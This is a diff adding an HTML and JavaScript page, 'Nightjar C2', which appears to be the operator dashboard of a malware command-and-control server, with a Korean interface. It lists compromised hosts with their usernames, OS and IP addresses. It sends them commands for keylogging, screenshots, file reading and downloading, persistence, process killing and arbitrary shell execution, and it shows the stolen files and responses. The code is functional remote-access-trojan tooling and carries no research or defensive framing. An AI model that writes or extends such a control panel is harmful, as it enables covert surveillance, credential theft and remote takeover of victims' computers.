@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<title>Nightjar C2</title>
+<style>
+:root { --bg: #0d1117; --card: #161b22; --border: #30363d; --text: #c9d1d9; --dim: #8b949e; --accent: #58a6ff; --green: #3fb950; --red: #f85149; --yellow: #d29922; }
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body { font-family: -apple-system, 'Segoe UI', sans-serif; background: var(--bg); color: var(--text); padding: 20px; }
+h1 { font-size: 1.4em; margin-bottom: 16px; color: var(--accent); }
+h2 { font-size: 1.1em; margin: 16px 0 8px; color: var(--dim); }
+.grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(320px, 1fr)); gap: 12px; }
+.card { background: var(--card); border: 1px solid var(--border); border-radius: 8px; padding: 16px; }
+.card h3 { font-size: 1em; margin-bottom: 8px; }
+.card .meta { font-size: 0.85em; color: var(--dim); line-height: 1.6; }
+.badge { display: inline-block; padding: 2px 8px; border-radius: 12px; font-size: 0.75em; font-weight: 600; }
+.badge.active { background: var(--green); color: #000; }
+.badge.inactive { background: var(--red); color: #fff; }
+.btn { background: var(--accent); color: #000; border: none; padding: 6px 14px; border-radius: 6px; cursor: pointer; font-size: 0.85em; font-weight: 600; margin: 2px; }
+.btn:hover { opacity: 0.85; }
+.btn.danger { background: var(--red); color: #fff; }
+.btn.small { padding: 3px 8px; font-size: 0.75em; }
+.cmd-row { display: flex; gap: 4px; flex-wrap: wrap; margin-top: 8px; }
+input, select { background: var(--bg); border: 1px solid var(--border); color: var(--text); padding: 4px 8px; border-radius: 4px; font-size: 0.85em; }
+#responses { margin-top: 12px; max-height: 400px; overflow-y: auto; }
+.resp-item { background: var(--bg); border: 1px solid var(--border); border-radius: 4px; padding: 8px; margin: 4px 0; font-size: 0.8em; }
+.resp-item .cmd { color: var(--accent); font-weight: 600; }
+.resp-item .ok { color: var(--green); }
+.resp-item .err { color: var(--red); }
+pre { white-space: pre-wrap; word-break: break-all; font-size: 0.8em; color: var(--dim); margin-top: 4px; }
+#detail { margin-top: 16px; }
+table { width: 100%; border-collapse: collapse; font-size: 0.85em; }
+th, td { text-align: left; padding: 6px 8px; border-bottom: 1px solid var(--border); }
+th { color: var(--dim); font-weight: 600; }
+</style>
+</head>
+<body>
+<h1>🦉 Nightjar C2</h1>
+<div id="agents" class="grid"></div>
+<div id="detail"></div>
+
+<script>
+let agents = [];
+let selectedAgent = null;
+
+async function refresh() {
+    const r = await fetch('/admin/agents');
+    agents = await r.json();
+    renderAgents();
+    if (selectedAgent) renderDetail();
+}
+
+function renderAgents() {
+    const el = document.getElementById('agents');
+    if (!agents.length) { el.innerHTML = '<p style="color:var(--dim)">에이전트 없음</p>'; return; }
+    el.innerHTML = agents.map(a => `
+        <div class="card" onclick="selectAgent('${a.agent_id}')" style="cursor:pointer">
+            <h3>${a.hostname || a.agent_id} <span class="badge ${a.active?'active':'inactive'}">${a.active?'ONLINE':'OFFLINE'}</span></h3>
+            <div class="meta">
+                <div>👤 ${a.username || '-'}</div>
+                <div>🖥 ${a.os_info || '-'}</div>
+                <div>🌐 ${a.ip || '-'}</div>
+                <div>⏱ ${a.last_seen ? new Date(a.last_seen*1000).toLocaleString() : '-'}</div>
+                <div>📦 파일: ${a.files.length} | 응답: ${a.responses}</div>
+            </div>
+        </div>
+    `).join('');
+}
+
+function selectAgent(id) {
+    selectedAgent = id;
+    renderDetail();
+}
+
+async function renderDetail() {
+    const el = document.getElementById('detail');
+    const a = agents.find(x => x.agent_id === selectedAgent);
+    if (!a) { el.innerHTML = ''; return; }
+
+    const cmds = ['sysinfo','keylog_start','keylog_stop','screenshot','file_list','file_read','file_download','proc_list','proc_kill','persist','unpersist','shell','sleep','jitter','exit'];
+    const cmdBtns = cmds.map(c => `<button class="btn small" onclick="sendCmd('${c}')">${c}</button>`).join('');
+
+    el.innerHTML = `
+        <h2>📋 ${a.hostname || a.agent_id} — 명령</h2>
+        <div class="cmd-row">${cmdBtns}</div>
+        <div id="cmd-args" style="margin-top:8px;display:none">
+            <input id="arg1" placeholder="인자1 (path/pid/ms/pct/cmd)">
+            <input id="arg2" placeholder="인자2 (선택)">
+            <button class="btn" onclick="sendCmdWithArgs()">전송</button>
+        </div>
+        <h2>📥 응답 (최근 50)</h2>
+        <div id="responses"></div>
+        <h2>📦 파일</h2>
+        <div id="files"></div>
+    `;
+    loadResponses();
+    loadFiles();
+}
+
+let currentCmd = '';
+function sendCmd(cmd) {
+    currentCmd = cmd;
+    const needsArgs = ['file_list','file_read','file_download','proc_kill','shell','sleep','jitter'].includes(cmd);
+    document.getElementById('cmd-args').style.display = needsArgs ? 'block' : 'none';
+    if (!needsArgs) doSend(cmd, {});
+}
+
+function sendCmdWithArgs() {
+    const args = {};
+    const a1 = document.getElementById('arg1').value;
+    const a2 = document.getElementById('arg2').value;
+    switch(currentCmd) {
+        case 'file_list': args.path = a1; break;
+        case 'file_read': args.path = a1; break;
+        case 'file_download': args.path = a1; break;
+        case 'proc_kill': args.pid = parseInt(a1); break;
+        case 'shell': args.cmd = a1; break;
+        case 'sleep': args.ms = parseInt(a1); break;
+        case 'jitter': args.pct = parseInt(a1); break;
+    }
+    doSend(currentCmd, args);
+}
+
+async function doSend(cmd, args) {
+    const r = await fetch(`/admin/agents/${selectedAgent}/command`, {
+        method: 'POST',
+        headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({cmd, args}),
+    });
+    const d = await r.json();
+    if (d.ok) setTimeout(refresh, 1000);
+}
+
+async function loadResponses() {
+    const r = await fetch(`/admin/agents/${selectedAgent}/responses`);
+    const resps = await r.json();
+    const el = document.getElementById('responses');
+    if (!el) return;
+    el.innerHTML = resps.slice().reverse().map(r => `
+        <div class="resp-item">
+            <span class="cmd">${r.cmd}</span>
+            <span class="${r.ok?'ok':'err'}">${r.ok?'✓':'✗'}</span>
+            ${r.error ? `<span class="err">${r.error}</span>` : ''}
+            ${r.data ? `<pre>${JSON.stringify(r.data, null, 2).slice(0, 2000)}</pre>` : ''}
+        </div>
+    `).join('') || '<p style="color:var(--dim)">응답 없음</p>';
+}
+
+async function loadFiles() {
+    const a = agents.find(x => x.agent_id === selectedAgent);
+    const el = document.getElementById('files');
+    if (!el || !a) return;
+    el.innerHTML = a.files.length
+        ? a.files.map(f => `<div><a href="/admin/agents/${selectedAgent}/files/${f}" style="color:var(--accent)">${f}</a></div>`).join('')
+        : '<p style="color:var(--dim)">파일 없음</p>';
+}
+
+refresh();
+setInterval(refresh, 3000);
+</script>
+</body>
+</html>
